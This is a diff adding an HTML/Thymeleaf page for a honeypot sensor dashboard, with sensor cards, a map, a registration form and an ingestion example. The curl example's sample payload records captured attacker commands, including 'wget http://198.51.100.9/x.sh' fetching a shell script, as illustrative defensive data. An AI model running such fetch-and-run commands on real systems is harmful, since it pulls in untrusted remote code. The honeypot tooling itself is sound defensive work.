@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="en" xmlns:th="http://www.thymeleaf.org">
+<head th:replace="~{fragments/layout :: head('Honeypot Sensors')}"></head>
+<body>
+<div class="shell">
+  <aside th:replace="~{fragments/layout :: sidebar}"></aside>
+  <div class="main">
+    <header th:replace="~{fragments/layout :: topbar}"></header>
+    <main class="page">
+      <div class="page-head">
+        <p>Sensor identity, status, event volume and ingestion health. Demo sensors only carry synthetic data.</p>
+        <div class="head-actions">
+          <button class="btn btn-primary" id="add-sensor"><i data-lucide="plus"></i>Register sensor</button>
+        </div>
+      </div>
+
+      <div class="banner" id="health"></div>
+      <section class="grid cols-3" id="sensors"></section>
+
+      <section class="grid cols-2-1">
+        <div class="card">
+          <div class="card-head"><h3><i data-lucide="map"></i>Deployment map</h3></div>
+          <div class="card-body flush" style="padding-top:12px"><div class="map" id="map"></div></div>
+        </div>
+        <div class="card">
+          <div class="card-head"><h3><i data-lucide="terminal-square"></i>Connect a real sensor</h3></div>
+          <div class="card-body" style="display:grid;gap:10px">
+            <p class="small muted">Point any honeypot at the ingestion API. Cowrie JSON logs can be posted as-is; other sensors use the generic session format.</p>
+            <div class="code-block">
+              <pre id="snippet">curl -X POST http://localhost:8080/api/v1/ingest/events \
+  -H "Content-Type: application/json" \
+  -H "X-Sensor-Key: &lt;sensor key&gt;" \
+  -d '{
+    "sensorId": "hp-hyd-ssh",
+    "srcIp": "203.0.113.45",
+    "dstPort": 22, "protocol": "ssh",
+    "countryCode": "NL", "country": "Netherlands",
+    "logins": [{"username":"root","password":"&lt;captured&gt;","success":true}],
+    "commands": ["uname -a", "wget http://198.51.100.9/x.sh"],
+    "downloads": [{"url":"http://198.51.100.9/x.sh","filename":"x.sh"}]
+  }'</pre>
+              <button class="btn btn-sm copy" id="copy-snippet"><i data-lucide="copy"></i></button>
+            </div>
+            <p class="small muted">Cowrie: <code>POST /api/v1/ingest/cowrie?sensorId=…</code> with a JSON array of Cowrie events.</p>
+          </div>
+        </div>
+      </section>
+
+      <div class="modal-backdrop" id="modal" role="dialog" aria-modal="true" aria-labelledby="modal-title">
+        <form class="modal" id="sensor-form">
+          <div class="modal-head"><h3 id="modal-title">Register honeypot sensor</h3><button type="button" class="btn btn-ghost btn-icon" id="modal-close" aria-label="Close"><i data-lucide="x"></i></button></div>
+          <div class="modal-body">
+            <div><label class="label" for="s-id">Sensor ID</label><input class="input" id="s-id" required placeholder="hp-blr-ssh" pattern="[a-z0-9-]+"></div>
+            <div><label class="label" for="s-name">Display name</label><input class="input" id="s-name" placeholder="Bengaluru SSH Trap"></div>
+            <div class="grid cols-2">
+              <div><label class="label" for="s-type">Honeypot type</label>
+                <select class="select" id="s-type"><option>cowrie</option><option>dionaea</option><option>conpot</option><option>glastopf</option><option>redis-honeypot</option><option>generic</option></select></div>
+              <div><label class="label" for="s-cc">Country code</label><input class="input" id="s-cc" maxlength="2" placeholder="IN"></div>
+            </div>
+            <div><label class="label" for="s-loc">Location</label><input class="input" id="s-loc" placeholder="Bengaluru, India"></div>
+            <div class="grid cols-2">
+              <div><label class="label" for="s-lat">Latitude</label><input class="input" id="s-lat" type="number" step="any" placeholder="12.97"></div>
+              <div><label class="label" for="s-lon">Longitude</label><input class="input" id="s-lon" type="number" step="any" placeholder="77.59"></div>
+            </div>
+            <div><label class="label" for="s-svc">Services (comma separated)</label><input class="input" id="s-svc" placeholder="SSH, Telnet"></div>
+          </div>
+          <div class="modal-foot"><button type="button" class="btn" id="modal-cancel">Cancel</button><button class="btn btn-primary" type="submit">Register</button></div>
+        </form>
+      </div>
+    </main>
+  </div>
+</div>
+<th:block th:replace="~{fragments/layout :: scripts}"></th:block>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/leaflet/1.9.4/leaflet.min.js"></script>
+<script>
+(function () {
+  const { api, post, num, esc, timeAgo, dateTime, toast } = HG;
+  const $ = (id) => document.getElementById(id);
+  const ICON = { cowrie: 'terminal', dionaea: 'shield', conpot: 'factory', glastopf: 'globe', 'redis-honeypot': 'database', generic: 'radar' };
+  let map, markers;
+
+  async function load() {
+    const [list, health] = await Promise.all([api('/api/v1/sensors'), api('/api/v1/sensors/health')]);
+    $('health').innerHTML = `<span class="grow">Sensor key ${health.sensorKeyConfigured ? 'is configured' : '<b>is not configured</b>, so sensors cannot authenticate with X-Sensor-Key'} · automatic registration is <b>${health.autoRegister ? 'on' : 'off'}</b> · ${num(health.rejectedUnknownSensorEvents)} events rejected from unknown sensors since start</span>`;
+    $('health').classList.toggle('warn', !health.sensorKeyConfigured || health.rejectedUnknownSensorEvents > 0);
+    const ORIGIN = { DEMO: ['badge-copper', 'Demo sensor'], DATASET: ['badge-muted', 'From dataset'], REGISTERED: ['badge-ok', 'Registered'], AUTO: ['badge-amber', 'Auto-registered'] };
+    const HEALTH = { OK: ['badge-ok', 'Ingestion OK'], NO_DATA: ['badge-muted', 'No data yet'], REJECTIONS: ['badge-danger', 'Rejections'] };
+    $('sensors').innerHTML = list.map(({ sensor: s, status, demo, uniqueAttackers, sessions, events, compromises, payloads, health: h }) => `
+      <article class="card sensor-card ${demo ? 'demo' : ''}">
+        <div class="sensor-top">
+          <span class="sensor-icon"><i data-lucide="${ICON[s.type] || 'radar'}"></i></span>
+          <div style="min-width:0;flex:1">
+            <div style="font-weight:700" class="truncate">${esc(s.name)}</div>
+            <div class="small muted">${esc(s.location)} · <span class="mono">${esc(s.id)}</span></div>
+          </div>
+          <span class="badge status-${status}"><span class="dot"></span>${status}</span>
+        </div>
+        <dl class="kv"><dt>Type</dt><dd>${esc(s.type)}</dd><dt>Honeypot address</dt><dd class="mono">${esc(s.honeypotAddress || 'Not reported')}</dd>
+          <dt>Last seen</dt><dd>${s.lastSeen ? dateTime(s.lastSeen) + ' (' + timeAgo(s.lastSeen) + ')' : 'Never'}</dd></dl>
+        <div class="camp-meta"><span class="badge ${ORIGIN[s.origin][0]}">${ORIGIN[s.origin][1]}</span><span class="badge ${HEALTH[h][0]}">${HEALTH[h][1]}</span>${(s.services || []).map((x) => `<span class="tag">${esc(x)}</span>`).join('')}</div>
+        <div class="stat-row">
+          <div><b>${num(events)}</b><span>events</span></div>
+          <div><b>${num(sessions)}</b><span>sessions</span></div>
+          <div><b>${num(uniqueAttackers)}</b><span>source IPs</span></div>
+        </div>
+        <div style="display:flex;justify-content:space-between;align-items:center;gap:6px;flex-wrap:wrap">
+          <span class="small muted">${num(compromises)} logins · ${num(payloads)} payload sessions</span>
+          <span style="display:flex;gap:6px">
+            <a class="btn btn-sm" href="/app/sessions?honeypot=${encodeURIComponent(s.id)}">Sessions</a>
+            <a class="btn btn-sm" href="/app/graph?honeypot=${encodeURIComponent(s.id)}">Graph</a>
+          </span>
+        </div>
+      </article>`).join('') || '<div class="card empty" style="grid-column:1/-1"><strong>No sensors</strong>Register one, or import a dataset to discover its honeypots.</div>';
+    HG.icons();
+    drawMap(list.map((x) => x.sensor));
+  }
+
+  function drawMap(sensors) {
+    if (!window.L) return;
+    if (!map) {
+      map = L.map('map', { scrollWheelZoom: false }).setView([20, 30], 2);
+      L.tileLayer('https://tile.openstreetmap.org/{z}/{x}/{y}.png', { attribution: '&copy; OpenStreetMap contributors', maxZoom: 8 }).addTo(map);
+      markers = L.layerGroup().addTo(map);
+    }
+    markers.clearLayers();
+    sensors.filter((s) => s.lat || s.lon).forEach((s) => {
+      L.marker([s.lat, s.lon], { icon: L.divIcon({ className: '', html: '<div class="sensor-marker"></div>', iconSize: [14, 14] }) })
+        .bindPopup(`<b>${esc(s.name)}</b><br>${esc(s.location)}<br>${num(s.events)} events`).addTo(markers);
+    });
+  }
+
+  const open = (v) => $('modal').classList.toggle('open', v);
+  $('add-sensor').onclick = () => { open(true); $('s-id').focus(); };
+  $('modal-close').onclick = $('modal-cancel').onclick = () => open(false);
+  $('modal').addEventListener('click', (e) => { if (e.target.id === 'modal') open(false); });
+  $('sensor-form').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    try {
+      await post('/api/v1/sensors', {
+        id: $('s-id').value.trim(), name: $('s-name').value.trim() || $('s-id').value.trim(), type: $('s-type').value,
+        location: $('s-loc').value.trim() || 'Unknown', countryCode: ($('s-cc').value || 'XX').toUpperCase(),
+        lat: parseFloat($('s-lat').value) || 0, lon: parseFloat($('s-lon').value) || 0,
+        services: $('s-svc').value.split(',').map((x) => x.trim()).filter(Boolean)
+      });
+      open(false); toast('Sensor registered', 'It is ONLINE once it reports its first session.'); load();
+    } catch (err) { toast('Registration failed', err.message, 'HIGH'); }
+  });
+  $('copy-snippet').onclick = () => HG.copy($('snippet').textContent);
+  load(); setInterval(load, 15000);
+})();
+</script>
+</body>
+</html>
